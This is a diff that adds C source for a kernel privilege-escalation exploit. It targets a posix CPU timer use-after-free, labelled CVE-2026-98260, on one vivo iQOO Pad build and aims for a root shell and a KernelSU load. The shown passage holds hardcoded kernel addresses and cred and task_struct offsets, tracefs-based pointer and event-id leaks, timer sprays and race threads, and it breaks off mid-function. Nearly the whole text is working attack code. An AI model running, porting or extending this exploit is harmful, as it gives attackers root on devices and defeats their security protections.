@@ -1,0 +1,2803 @@
+/*
+ * CVE-2026-98260 posix cpu timers: uid-0 shell + KernelSU late-load
+ * Target : vivo iQOO Pad 2 (iPA2453 / DPD2345), firmware 16.2.11.5
+ * Kernel : 6.1.172-android14-11-maybe-dirty
+ * SELinux: Enforcing
+ * Patches: absent
+ * Mitig. : KASLR=on SMEP=on SMAP=on PAN=on; KASAN compiled but disabled
+ *
+ * Adapted from woshigenm/CVE-2026-98260 (MIT) and the other 98260 ports.
+ * The trigger, slab layout and offsets are the same; the do_timer_create
+ * call site and the tracefs event ids are per-build and are re-derived here.
+ *
+ * Two endgames:
+ *
+ *   default / shell / verify
+ *     One zero write to the child's real cred clears uid/gid.  The child
+ *     calls setuid(0) and execs sh -> uid 0 in u:r:shell:s0.  This is a
+ *     shell-domain root with only the bounding-set capabilities.
+ *
+ *   fake
+ *     Point task->cred at a fake full-capability cred in the reclaimed
+ *     order-1 page, then fix uid/gid.  The child forks a worker; fork's
+ *     prepare_creds() normalizes cred/real_cred and allocates a real SELinux
+ *     blob.  The worker execs ksud late-load, which resolves the installed
+ *     manager's libksud.so and loads the matching android14-6.1 module.
+ *     The parent exits once the handoff is verified, closing the socket
+ *     buffers that held the fake cred page.
+ *
+ * The trigger leaves a stale timerqueue node behind whenever a plant wins the
+ * UAF but the spray fails to reclaim the page: the zombie is then held on
+ * purpose and the run exits non-zero, because reaping an uncontrolled node
+ * panics this kernel.  Reboot is the only cleanup for that case; a run that
+ * fails without holding a node simply exits and can be retried as-is.  Event
+ * ids and the linear-map base are discovered at runtime; the tracefs metadata
+ * files are not readable from the shell domain.
+ */
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdarg.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <poll.h>
+#include <sched.h>
+#include <signal.h>
+#include <stdint.h>
+#include <stdatomic.h>
+#include <time.h>
+#include <pthread.h>
+#include <sys/mman.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/wait.h>
+#include <sys/prctl.h>
+#include <sys/resource.h>
+#include <sys/utsname.h>
+#include <sys/stat.h>
+
+#define TR "/sys/kernel/tracing"
+#define CPU_TRIG 2
+#define NTIMERS 4096
+#define VICTIM_IDX 2048
+#define PREFILL_TIMERS 4096
+#define VMA_COUNT 50000
+#define HELPER_STACK (1 << 20)
+#define LOCKERS 3
+#define PAGE 4096UL
+#define SOCKBUF 8192
+#define MIN_PAGE_PAIRS 64
+
+/* ---- per-build constants -----------------------------------------------
+ *
+ * Everything below describes one kernel image.  Porting to another build
+ * means re-deriving all four groups:
+ *   - static addresses  = /proc/kallsyms minus slide,
+ *                         slide = _text - KIMAGE_TEXT_BASE
+ *   - struct offsets    = /sys/kernel/btf/vmlinux
+ *   - call-site low21   = disassemble the extracted arm64 Image and read the
+ *                         return site of the alloc call, then confirm it
+ *                         against a live ftrace capture
+ *   - tracefs event ids = image properties too, but they are discovered at
+ *                         run time and never hardcoded here
+ *
+ * The static column is only valid while KIMAGE_TEXT_BASE keeps its default;
+ * g_slide is measured at run time from the timer alloc site, so a different
+ * link base shifts every static address consistently and cancels out.
+ */
+
+/* do_timer_create's kmem_cache_alloc return-site (iPA2453 build). */
+#define STATIC_TIMER_SITE 0xffffffc0081a2f44ULL
+#define TIMER_SITE_LOW21 0x1a2f44ULL
+#define TIMER_ALLOC 0x108ULL
+
+/*
+ * cred_jar on this build: the slab object is 0xc0 (HWCACHE aligned) and the
+ * requested size is either 0xb0 or 0xb8 depending on how the vendor patched
+ * struct cred.  Both are accepted at scan time so the profile does not have
+ * to guess; the object size is additionally confirmed from /proc/slabinfo at
+ * run time (see slab_object_size) and the built-in value is only a fallback.
+ */
+#define CRED_REQ_A 0xb0ULL
+#define CRED_REQ_B 0xb8ULL
+#define CRED_ALLOC 0xc0ULL
+
+/* Link-time addresses (embedded kallsyms minus the KASLR slide). */
+#define SELINUX_STATE_STATIC 0xffffffc00a58c468ULL
+#define PANIC_ON_WARN_STATIC 0xffffffc00a1fac0cULL
+
+/*
+ * cred layout: this kernel keeps the 4-byte atomic_t usage at offset 0, so
+ * uid sits at 0x4 and the whole uid/gid block is 4 bytes lower than on a
+ * 6.6/6.12 build.  euid therefore lands in the upper half of the word that
+ * carries the rb_left target and needs its own zero plant (CRED_EUID_OFF).
+ */
+#define CRED_UID_OFF 0x4ULL
+#define CRED_EUID_OFF 0x14ULL
+
+/* task_struct layout (BTF). */
+#define OFF_TASK_CRED 0x838ULL
+#define COPY_PROCESS_LOW21 0xada88ULL
+#define TASK_ALLOC_BYTES 0x1500ULL
+#define FULLCAP 0x1ffffffffffULL
+
+/* cred internal offsets (BTF).  The CVE primitive is an 8-byte store, so
+ * these must land on the exact field: writing one word too early here makes
+ * cap_inheritable invalid and execve() returns EINVAL before anything runs.
+ * On this build the caps are 8-byte aligned at 0x28..0x48. */
+#define OFF_CRED_CAP_INH 0x28ULL
+#define OFF_CRED_CAP_PERM 0x30ULL
+#define OFF_CRED_CAP_EFF 0x38ULL
+#define OFF_CRED_CAP_BSET 0x40ULL
+#define OFF_CRED_CAP_AMB 0x48ULL
+#define OFF_CRED_SECURITY 0x78ULL
+#define OFF_CRED_USER 0x80ULL
+#define OFF_CRED_USER_NS 0x88ULL
+#define OFF_CRED_UCOUNTS 0x90ULL
+#define OFF_CRED_GROUP_INFO 0x98ULL
+#define CRED_SIZE 0xb8ULL
+
+/* Link-time symbols for the fake cred's refcounted sub-objects. */
+#define ROOT_USER_STATIC 0xffffffc00a221088ULL
+#define INIT_USER_NS_STATIC 0xffffffc00a220df0ULL
+#define INIT_UCOUNTS_STATIC 0xffffffc00a222938ULL
+#define INIT_GROUPS_STATIC 0xffffffc00a2223a8ULL
+#define SELINUX_BLOB_OFF 0x0ULL
+#define SELINUX_SID_KERNEL 1U /* selinux_init writes osid/sid=1/1 */
+
+/* One timer/task allocation path on this image; keep the second slot compatible. */
+#define STATIC_TIMER_SITE_2 0xffffffc0081a2f44ULL
+#define TIMER_SITE_LOW21_2 0x1a2f44ULL
+#define COPY_PROCESS_LOW21_2 0xada88ULL
+static int g_timer_site_kind = 0;
+
+/* vivo vr.ko: __tracepoint_sys_exit, funcs at +0x40 on this ABI.  Layout
+ * confirmed two ways: BTF (name@0x00 ... funcs@0x40) and the Image itself
+ * (the +0x00 qword points at the "sys_exit" string, +0x40 is the only NULL
+ * callback slot).  A newer kernel that grows another member before funcs
+ * shifts this -- re-check against BTF after any kernel bump. */
+#define TP_STATIC 0xffffffc00a3c9ec0ULL
+#define TP_FUNCS_OFF 0x40ULL
+#define KSU_PKG "me.weishu.kernelsu"
+
+#define CHILD_HELLO 0x52445931
+#define CHILD_MAGIC 0x50474552
+
+struct child_report
+{
+    int magic;
+    int uid, euid;
+    int setuid_ret, setuid_errno;
+    int ruid, reuid, rsuid;
+};
+
+static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;
+static _Atomic int g_exec_tid, g_target_tgid;
+static void *g_frag_base;
+static size_t g_frag_len;
+static int g_ready_w = -1, g_ack_r = -1, g_tid_w = -1;
+static int g_timer_go_r = -1, g_timer_go_w = -1;
+static int g_cpu = CPU_TRIG;
+static unsigned long long g_base;
+static unsigned long long g_rel_static, g_rel_off;
+static int g_rel_mode;
+static unsigned long long g_slide;
+static int g_held;
+static int g_fake_stage;
+static int g_full_shell;
+static int g_root_ok;
+static int g_diag;
+static unsigned long long g_child_task;
+static unsigned g_t_page_alloc, g_t_page_free;
+/* cred_jar object size, confirmed from /proc/slabinfo at start-up. */
+static unsigned long long g_cred_alloc = CRED_ALLOC;
+
+static void logf(const char *fmt, ...);
+
+static void slab_usage(const char *tag)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char line[256];
+
+    if (!f)
+        return;
+    while (fgets(line, sizeof(line), f))
+    {
+        unsigned active = 0, total = 0;
+
+        if (strncmp(line, "posix_timers_cache", 18))
+            continue;
+        if (sscanf(line, "posix_timers_cache %u %u", &active, &total) == 2)
+            logf("[slab] %s active=%u total=%u\n", tag, active, total);
+        break;
+    }
+    fclose(f);
+}
+
+static void logf(const char *fmt, ...)
+{
+    va_list ap;
+    char buf[1024];
+    int saved_errno = errno;
+
+    va_start(ap, fmt);
+    vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    fputs(buf, stdout);
+    fflush(stdout);
+    errno = saved_errno;
+}
+
+static int wr(const char *p, const char *s)
+{
+    int fd = open(p, O_WRONLY);
+    if (fd < 0)
+        return -1;
+    int r = write(fd, s, strlen(s));
+    close(fd);
+    return r < 0 ? -1 : 0;
+}
+static void pin(int cpu)
+{
+    cpu_set_t set;
+    CPU_ZERO(&set);
+    CPU_SET(cpu, &set);
+    sched_setaffinity(0, sizeof(set), &set);
+}
+static unsigned u32(const unsigned char *b, size_t o)
+{
+    unsigned v;
+    memcpy(&v, b + o, 4);
+    return v;
+}
+static unsigned long long u64(const unsigned char *b, size_t o)
+{
+    unsigned long long v;
+    memcpy(&v, b + o, 8);
+    return v;
+}
+
+static void enable_events(void)
+{
+    static const char *evs[] = {
+        "enable_event:kmem:kmem_cache_alloc\n",
+        "enable_event:kmem:mm_page_free\n",
+        "enable_event:kmem:mm_page_alloc\n",
+    };
+    for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
+        wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
+}
+
+static void drain_cpu(int cpu)
+{
+    unsigned char tmp[65536];
+    char path[128];
+    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    int fd = open(path, O_RDONLY | O_NONBLOCK);
+    if (fd < 0)
+        return;
+    while (read(fd, tmp, sizeof(tmp)) > 0)
+        ;
+    close(fd);
+}
+static void trace_start(void)
+{
+    wr(TR "/tracing_on", "0");
+    wr(TR "/trace", "\n");
+    drain_cpu(g_cpu);
+    wr(TR "/tracing_on", "1");
+}
+static void trace_stop(void) { wr(TR "/tracing_on", "0"); }
+
+static long read_cpu(int cpu, unsigned char *buf, size_t cap)
+{
+    char path[128];
+    size_t tot = 0;
+    snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+    int fd = open(path, O_RDONLY | O_NONBLOCK);
+    if (fd < 0)
+        return -1;
+    while (tot < cap)
+    {
+        ssize_t r = read(fd, buf + tot, cap - tot);
+        if (r <= 0)
+            break;
+        tot += (size_t)r;
+    }
+    close(fd);
+    return (long)tot;
+}
+
+static int is_kernel_ptr(unsigned long long v)
+{
+    return (v >> 48) == 0xffffULL;
+}
+
+/*
+ * Raw ftrace field layout (per-boot ids have no readable metadata):
+ *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr, [i+16] req, [i+24] alloc
+ *   mm_page_alloc/free: [i-8] type, [i-4] pid, [i] pfn, [i+8] order
+ */
+static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
+                             unsigned long long *out, int max,
+                             unsigned long long *first_site)
+{
+    int cnt = 0;
+
+    for (size_t i = 8; i + 32 <= n; i += 4)
+    {
+        unsigned long long site, ptr;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        {
+            unsigned long long low = site & 0x1fffffULL;
+            if (low != TIMER_SITE_LOW21 && low != TIMER_SITE_LOW21_2)
+                continue;
+            if (!cnt && !first_site) g_timer_site_kind = (low == TIMER_SITE_LOW21) ? 0 : 1;
+        }
+        ptr = u64(b, i + 8);
+        if (u64(b, i + 16) != TIMER_ALLOC ||
+            u64(b, i + 24) != TIMER_ALLOC || !is_kernel_ptr(ptr))
+            continue;
+        if (!cnt && first_site)
+            *first_site = site;
+        if (cnt < max)
+            out[cnt++] = ptr;
+    }
+    return cnt;
+}
+
+/*
+ * Object size of a named slab cache, read from /proc/slabinfo.  The cred_jar
+ * object size decides whether the kmem trace filter matches the real cred
+ * allocation, so it is read from the running kernel instead of being trusted
+ * blindly.  Returns 0 when the cache is unknown.
+ */
+static unsigned long long slab_object_size(const char *name)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char ln[256];
+    unsigned long long r = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(ln, sizeof(ln), f))
+    {
+        unsigned a, t, sz, ops, pps;
+
+        if (strncmp(ln, name, strlen(name)))
+            continue;
+        if (sscanf(ln, "%*s %u %u %u %u %u", &a, &t, &sz, &ops, &pps) == 5)
+            r = sz;
+        break;
+    }
+    fclose(f);
+    return r;
+}
+
+/* posix_timers_cache active object count, used by the PCP reclaim path. */
+static long slab_active(void)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char ln[256];
+    long r = -1;
+
+    if (!f)
+        return -1;
+    while (fgets(ln, sizeof(ln), f))
+    {
+        unsigned a, t, sz, ops, pps;
+
+        if (strncmp(ln, "posix_timers_cache", 18))
+            continue;
+        if (sscanf(ln, "posix_timers_cache %u %u %u %u %u",
+                   &a, &t, &sz, &ops, &pps) == 5)
+            r = (long)a;
+        break;
+    }
+    fclose(f);
+    return r;
+}
+
+static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
+                            unsigned long long *site_out,
+                            unsigned long long *ptr_out)
+{
+    int found = 0;
+
+    for (size_t i = 16; i + 24 <= n; i += 4)
+    {
+        unsigned long long site, ptr;
+
+        if (u32(b, i - 12) != (unsigned)pid)
+            continue;
+        ptr = u64(b, i);
+        if (!is_kernel_ptr(ptr) || u64(b, i + 16) != g_cred_alloc)
+            continue;
+        /* The requested size differs between vendor builds (0xb0 vs 0xb8);
+         * accept either so the profile does not depend on that guess. */
+        if (u64(b, i + 8) != CRED_REQ_A && u64(b, i + 8) != CRED_REQ_B)
+            continue;
+        site = u64(b, i - 8);
+        if (!is_kernel_ptr(site))
+            continue;
+        if (!found)
+        {
+            *site_out = site;
+            *ptr_out = ptr;
+        }
+        found++;
+    }
+    return found;
+}
+
+static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
+                            unsigned long long *out)
+{
+    int found = 0;
+
+    for (size_t i = 8; i + 32 <= n; i += 4)
+    {
+        unsigned long long site, ptr, req, alloc;
+
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        {
+            unsigned long long low = site & 0x1fffffULL;
+            if (low != COPY_PROCESS_LOW21 && low != COPY_PROCESS_LOW21_2)
+                continue;
+        }
+        ptr = u64(b, i + 8);
+        req = u64(b, i + 16);
+        alloc = u64(b, i + 24);
+        if (!is_kernel_ptr(ptr))
+            continue;
+        /* task_struct_cachep rounds 0x1440 to 0x1640 on this build. */
+        if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES &&
+            req != 0x1440 && alloc != 0x1440 &&
+            req != 0x1640 && alloc != 0x1640)
+            continue;
+        *out = ptr;
+        found++;
+    }
+    return found;
+}
+
+static int scan_page_free(const unsigned char *b, size_t n,
+                          unsigned long long pfn)
+{
+    for (size_t i = 16; i + 12 <= n; i += 4)
+    {
+        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
+            continue;
+        if ((u32(b, i - 8) & 0xffff) == g_t_page_free)
+            return 1;
+    }
+    return 0;
+}
+
+struct page_pair
+{
+    unsigned long long pfn;
+    unsigned alloc_type, free_type, hits;
+};
+
+/*
+ * Page event ids are assigned at boot and the tracefs metadata is root-only.
+ * Allocate/free anonymous pages and pair the same pfn: first alloc, then free.
+ */
+static int discover_page_types(unsigned char *raw)
+{
+    struct page_pair pairs[2048];
+    int np = 0, me = getpid();
+    size_t len = 1024 * PAGE;
+    unsigned char *m;
+    long n;
+    char prev_buf[32];
+
+    /* Zeroed on purpose.  This stack array used to be left uninitialised, and
+     * `free_type` is only ever written when a pfn is seen a *second* time --
+     * every other slot therefore held garbage, which sailed through the
+     * "free_type != 0" filter below and won the hits vote.  Seen in practice
+     * as page_free=0x63617274 ("cart" from the previous stack frame), after
+     * which every free-detection scan silently failed and the plant never saw
+     * its own page come back. */
+    memset(pairs, 0, sizeof(pairs));
+
+    trace_stop();
+    wr(TR "/trace", "\n");
+    for (int c = 0; c < 8; c++)
+        drain_cpu(c);
+
+    /* The ring buffer default is small (well under a megabyte per CPU on some
+     * builds), and event discovery maps 4 MB of anon pages at once -- the
+     * alloc/free pairs fall off the back of the ring before the reader drains
+     * it, discovery comes back with a handful of pairs, and MIN_PAGE_PAIRS
+     * then (correctly) refuses to proceed.  That reads as "the exploit stopped
+     * working" when in fact only the ring was too small.
+     *
+     * The previous size is read first and put back after the capture: this is
+     * per-CPU state, so leaving 16 MB/CPU behind pins that much kernel memory
+     * for the rest of the boot. */
+    {
+        int pfd = open(TR "/buffer_size_kb", O_RDONLY);
+        ssize_t pn = -1;
+
+        prev_buf[0] = '\0';
+        if (pfd >= 0)
+        {
+            pn = read(pfd, prev_buf, sizeof(prev_buf) - 1);
+            close(pfd);
+        }
+        if (pn > 0)
+        {
+            prev_buf[pn] = '\0';
+            if (!strchr(prev_buf, '\n'))
+                strncat(prev_buf, "\n", sizeof(prev_buf) - strlen(prev_buf) - 1);
+        }
+        else
+            prev_buf[0] = '\0';
+    }
+    wr(TR "/buffer_size_kb", "16384\n");
+    trace_start();
+    m = mmap(NULL, len, PROT_READ | PROT_WRITE,
+             MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (m == MAP_FAILED)
+    {
+        trace_stop();
+    /* The enlarged trace ring is deliberately kept: the plant stage
+     * watches mm_page_free / mm_page_alloc in the same ring and the
+     * post-reboot default of ~7 KB per CPU overflows long before
+     * the victim page comes back. */
+        return -1;
+    }
+    for (size_t i = 0; i < len; i += PAGE)
+        m[i] = 1;
+    munmap(m, len);
+    usleep(30000);
+    trace_stop();
+    /* The enlarged trace ring is deliberately kept: the plant stage
+     * watches mm_page_free / mm_page_alloc in the same ring and the
+     * post-reboot default of ~7 KB per CPU overflows long before
+     * the victim page comes back. */
+    n = read_cpu(g_cpu, raw, 32u << 20);
+    logf("[ids] trace bytes=%ld\n", n);
+    if (n <= 0)
+        return -1;
+    for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+    {
+        unsigned long long pfn = u64(raw, i);
+        unsigned order, type;
+
+        if (pfn >= (1ULL << 26))
+            continue;
+        order = u32(raw, i + 8);
+        if (order > 10)
+            continue;
+        if (u32(raw, i - 4) != (unsigned)me)
+            continue;
+        type = u32(raw, i - 8) & 0xffff;
+        if (!type || type > 1024)
+            continue;
+        for (int k = 0; k < np; k++)
+        {
+            if (pairs[k].pfn == pfn)
+            {
+                if (!pairs[k].alloc_type)
+                    pairs[k].alloc_type = type;
+                else if (!pairs[k].free_type)
+                    pairs[k].free_type = type;
+                pairs[k].hits++;
+                goto next;
+            }
+        }
+        if (np < 2048)
+        {
+            pairs[np].pfn = pfn;
+            pairs[np].alloc_type = type;
+            pairs[np].hits = 1;
+            np++;
+        }
+    next:;
+    }
+
+    if (np < MIN_PAGE_PAIRS)
+    {
+        logf("[-] page event discovery unreliable: pairs=%d < %d; refusing UAF\n",
+             np, MIN_PAGE_PAIRS);
+        return -1;
+    }
+
+    {
+        /* Vote the role of each type id over ALL paired pfns rather than
+         * trusting whichever single pfn happened to get the most hits.
+         *
+         * The pairing rule is "first sighting is the alloc, second is the
+         * free", which holds within one CPU's ring order -- but a page that
+         * was allocated before the window and freed inside it contributes a
+         * free record first for that pfn.  A few hundred such pfns are enough
+         * to flip the single-best-pair answer, and a swapped pair silently
+         * aims the UAF with alloc and free exchanged.  Aggregating the votes
+         * keeps the majority correct. */
+        unsigned long long first_vote[1025], second_vote[1025];
+        unsigned alloc = 0, freed = 0;
+        unsigned long long best_first = 0, best_second = 0;
+
+        memset(first_vote, 0, sizeof(first_vote));
+        memset(second_vote, 0, sizeof(second_vote));
+        for (int k = 0; k < np; k++)
+        {
+            if (!pairs[k].alloc_type || !pairs[k].free_type ||
+                pairs[k].alloc_type == pairs[k].free_type)
+                continue;
+            first_vote[pairs[k].alloc_type] += pairs[k].hits;
+            second_vote[pairs[k].free_type] += pairs[k].hits;
+        }
+        for (int t = 1; t <= 1024; t++)
+            if (first_vote[t] > best_first)
+            {
+                best_first = first_vote[t];
+                alloc = (unsigned)t;
+            }
+        for (int t = 1; t <= 1024; t++)
+            if ((unsigned)t != alloc && second_vote[t] > best_second)
+            {
+                best_second = second_vote[t];
+                freed = (unsigned)t;
+            }
+        if (!alloc || !freed)
+        {
+            logf("[-] page event ids not found (records=%zu pairs=%d)\n",
+                 (size_t)n, np);
+            return -1;
+        }
+        g_t_page_alloc = alloc;
+        g_t_page_free = freed;
+    }
+    logf("[ids] page_alloc=%u page_free=%u pairs=%d\n",
+         g_t_page_alloc, g_t_page_free, np);
+    return 0;
+}
+
+/*
+ * Vote the linear-map base from the target's timer slabs and same-PID order-1
+ * page_alloc pfns.  Partial-slab pairings are noise; the true base wins by
+ * roughly one vote per slab.
+ */
+struct base_slot
+{
+    unsigned long long key;
+    int cnt;
+};
+
+static unsigned long long plant_base(const unsigned char *b, size_t n, int pid,
+                                     const unsigned long long *ptrs, int nrec,
+                                     int *out_slabs, int *out_pfns)
+{
+    enum
+    {
+        MAXS = 256,
+        MAXP = 512,
+        HBITS = 16,
+        HSIZE = 1 << HBITS
+    };
+    unsigned long long slabs[MAXS], pfns[MAXP];
+    static struct base_slot tab[HSIZE];
+    int ns = 0, np = 0;
+    unsigned long long best_base = 0, best_cnt = 0;
+
+    memset(tab, 0, sizeof(tab));
+    for (int i = 0; i < nrec && ns < MAXS; i++)
+    {
+        unsigned long long s = ptrs[i] & ~0x1fffULL;
+        int dup = 0;
+
+        for (int j = 0; j < ns; j++)
+            if (slabs[j] == s)
+            {
+                dup = 1;
+                break;
+            }
+        if (!dup)
+            slabs[ns++] = s;
+    }
+    for (size_t i = 16; i + 12 <= n && np < MAXP; i += 4)
+    {
+        unsigned long long pfn = u64(b, i);
+        int dup = 0;
+
+        if (pfn >= (1ULL << 26) || (int)u32(b, i + 8) != 1 ||
+            u32(b, i - 4) != (unsigned)pid ||
+            (u32(b, i - 8) & 0xffff) != g_t_page_alloc)
+            continue;
+        for (int j = 0; j < np; j++)
+            if (pfns[j] == pfn)
+            {
+                dup = 1;
+                break;
+            }
+        if (!dup)
+            pfns[np++] = pfn;
+    }
+    for (int i = 0; i < ns; i++)
+    {
+        for (int j = 0; j < np; j++)
+        {
+            unsigned long long base = slabs[i] - (pfns[j] << 12);
+            unsigned h = (unsigned)((base >> 12) * 2654435761u) &
+                         (HSIZE - 1);
+
+            for (int k = 0; k < 64; k++, h = (h + 1) & (HSIZE - 1))
+            {
+                if (!tab[h].key)
+                {
+                    tab[h].key = base;
+                    tab[h].cnt = 1;
+                    break;
+                }
+                if (tab[h].key == base)
+                {
+                    tab[h].cnt++;
+                    break;
+                }
+            }
+        }
+    }
+    for (int i = 0; i < HSIZE; i++)
+        if (tab[i].key && (unsigned long long)tab[i].cnt > best_cnt)
+        {
+            best_cnt = tab[i].cnt;
+            best_base = tab[i].key;
+        }
+    *out_slabs = ns;
+    *out_pfns = np;
+    return best_cnt >= 8 ? best_base : 0;
+}
+
+static unsigned long long calibrate_base(unsigned char *raw)
+{
+    unsigned long long hist[64] = {0}, hcnt[64] = {0};
+    unsigned long long recent[64];
+    unsigned long long ptrs[512];
+    int hc = 0, rn = 0, made = 0, me = getpid();
+    long n;
+
+    trace_start();
+    for (int i = 0; i < 512; i++)
+    {
+        struct sigevent ev;
+        timer_t t;
+
+        memset(&ev, 0, sizeof(ev));
+        ev.sigev_notify = SIGEV_NONE;
+        if (timer_create(CLOCK_MONOTONIC, &ev, &t))
+            break;
+        made++;
+    }
+    usleep(3000);
+    trace_stop();
+    n = read_cpu(g_cpu, raw, 32u << 20);
+    if (n <= 0)
+        return 0;
+
+    {
+        int c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
+
+        for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+        {
+            unsigned long long pfn = u64(raw, i);
+
+            if (pfn >= (1ULL << 26) || (int)u32(raw, i + 8) != 1 ||
+                u32(raw, i - 4) != (unsigned)me ||
+                (u32(raw, i - 8) & 0xffff) != g_t_page_alloc)
+                continue;
+            if (rn == 64)
+                memmove(recent, recent + 1, 63 * sizeof(recent[0])), rn--;
+            recent[rn++] = pfn;
+        }
+        for (int i = 0; i < c; i++)
+        {
+            unsigned long long slab = ptrs[i] & ~0x1fffULL;
+
+            for (int j = 0; j < rn; j++)
+            {
+                unsigned long long base = slab - (recent[j] << 12);
+                int f = 0;
+
+                for (int k = 0; k < hc; k++)
+                    if (hist[k] == base)
+                    {
+                        hcnt[k]++;
+                        f = 1;
+                        break;
+                    }
+                if (!f && hc < 64)
+                {
+                    hist[hc] = base;
+                    hcnt[hc] = 1;
+                    hc++;
+                }
+            }
+        }
+    }
+    {
+        unsigned long long best = 0, bestc = 0;
+
+        for (int k = 0; k < hc; k++)
+            if (hcnt[k] > bestc)
+            {
+                bestc = hcnt[k];
+                best = hist[k];
+            }
+        logf("[base] made=%d best=%#llx count=%llu\n", made, best, bestc);
+        return bestc >= 4 ? best : 0;
+    }
+}
+
+static void kick_rss(void)
+{
+    size_t n = (size_t)32 << 20;
+    char *p = mmap(NULL, n, PROT_READ | PROT_WRITE,
+                   MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+
+    if (p == MAP_FAILED)
+        return;
+    for (size_t i = 0; i < n; i += PAGE)
+        p[i] = 1;
+    munmap(p, n);
+}
+
+static timer_t *g_prefill;
+
+static void prefill_timers(int n)
+{
+    struct sigevent ev;
+
+    g_prefill = calloc((size_t)n, sizeof(*g_prefill));
+    if (!g_prefill)
+        return;
+    memset(&ev, 0, sizeof(ev));
+    ev.sigev_notify = SIGEV_NONE;
+    for (int i = 0; i < n; i++)
+    {
+        if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]))
+            break;
+    }
+}
+
+static int prepare_fragmented_range(void)
+{
+    size_t len = (size_t)VMA_COUNT * PAGE;
+    int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
+    void *base;
+    if (fd < 0 || ftruncate(fd, PAGE))
+        return -1;
+    base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (base == MAP_FAILED)
+        return -1;
+    for (unsigned long i = 0; i < VMA_COUNT; i++)
+    {
+        void *want = (char *)base + i * PAGE;
+        if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
+            return -1;
+    }
+    close(fd);
+    g_frag_base = base;
+    g_frag_len = len;
+    return 0;
+}
+
+static int locker_fn(void *x)
+{
+    int prot = PROT_NONE;
+    unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
+    (void)x;
+
+    pin(slot ? 3 : 1);
+    while (!atomic_load(&g_go))
+        sched_yield();
+    atomic_fetch_add(&g_locker_started, 1);
+    while (!atomic_load(&g_stop))
+    {
+        syscall(SYS_mprotect, g_frag_base, g_frag_len, prot);
+        prot = prot == PROT_NONE ? PROT_READ : PROT_NONE;
+    }
+    _exit(0);
+}
+static int killer_fn(void *x)
+{
+    int tid, tgid;
+    (void)x;
+
+    pin(2);
+    while (!(tid = atomic_load(&g_exec_tid)))
+        sched_yield();
+    tgid = atomic_load(&g_target_tgid);
+    for (;;)
+    {
+        long r = syscall(SYS_tgkill, tgid, tid, 0);
+        if (r < 0 && errno == ESRCH)
+            break;
+        sched_yield();
+    }
+    syscall(SYS_tgkill, tgid, tgid, SIGKILL);
+    atomic_store(&g_stop, 1);
+    _exit(0);
+}
+static int spawn_vm_helper(int (*fn)(void *))
+{
+    void *st = mmap(NULL, HELPER_STACK, PROT_READ | PROT_WRITE,
+                    MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (st == MAP_FAILED)
+        return -1;
+    int p = clone(fn, (char *)st + HELPER_STACK, CLONE_VM | SIGCHLD, NULL);
+    if (p < 0)
+        munmap(st, HELPER_STACK);
+    return p;
+}
+
+static void *exec_thread(void *x)
+{
+    struct sigevent ev_none, ev_victim;
+    struct itimerspec dormant;
+    char b = 'R', ack;
+    char *const argv[] = {(char *)"", NULL};
+    char *const envp[] = {NULL};
+    (void)x;
+    pin(2);
+    prctl(PR_SET_NAME, "yexec", 0, 0, 0);
+    memset(&ev_none, 0, sizeof(ev_none));
+    ev_none.sigev_notify = SIGEV_NONE;
+    memset(&ev_victim, 0, sizeof(ev_victim));
+    ev_victim.sigev_notify = SIGEV_SIGNAL;
+    ev_victim.sigev_signo = SIGRTMIN;
+    memset(&dormant, 0, sizeof(dormant));
+    dormant.it_value.tv_sec = 3600;
+
+    if (write(g_ready_w, &b, 1) != 1)
+        _exit(117);
+    if (read(g_ack_r, &ack, 1) != 1)
+        _exit(118);
+
+    for (int i = 0; i < NTIMERS; i++)
+    {
+        timer_t t;
+        struct sigevent *e = (i == VICTIM_IDX) ? &ev_victim : &ev_none;
+        if (timer_create(CLOCK_THREAD_CPUTIME_ID, e, &t))
+            _exit(120);
+        if (i == VICTIM_IDX && timer_settime(t, 0, &dormant, NULL))
+            _exit(121);
+    }
+    {
+        int tid = (int)syscall(SYS_gettid);
+        atomic_store(&g_exec_tid, tid);
+        if (write(g_tid_w, &tid, sizeof(tid)) != sizeof(tid))
+            _exit(122);
+    }
+    /* Keep the target paused until the parent has captured V and armed the
+     * spray; the free still has not happened at this point. */
+    if (g_timer_go_r >= 0)
+    {
+        char tgo;
+
+        if (read(g_timer_go_r, &tgo, 1) != 1)
+            _exit(124);
+    }
+    atomic_store(&g_go, 1);
+    while (atomic_load(&g_locker_started) < LOCKERS)
+        sched_yield();
+    for (volatile unsigned long i = 0; i < 5000000UL; i++)
+        __asm__ volatile("" ::: "memory");
